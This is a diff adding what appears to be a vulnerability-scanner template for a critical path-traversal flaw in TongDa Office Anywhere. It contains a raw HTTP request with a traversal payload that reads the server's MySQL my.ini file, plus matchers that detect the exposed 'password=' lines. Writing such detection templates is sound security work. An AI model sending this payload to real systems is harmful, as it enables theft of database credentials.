@@ -1,0 +1,36 @@
+id: tongda-path-traversal
+info:
+  name: Office Anywhere TongDa - Path Traversal
+  severity: critical
+  tags:
+  - tongda
+  - lfi
+  - vuln
+requests:
+- raw:
+  - 'POST /ispirit/interface/gateway.php HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    json={"url":"/general/../../mysql5/my.ini"}
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - '[mysql]'
+    - password=
+  - type: word
+    part: header
+    condition: or
+    words:
+    - text/html
+  - type: status
+    status:
+    - 200
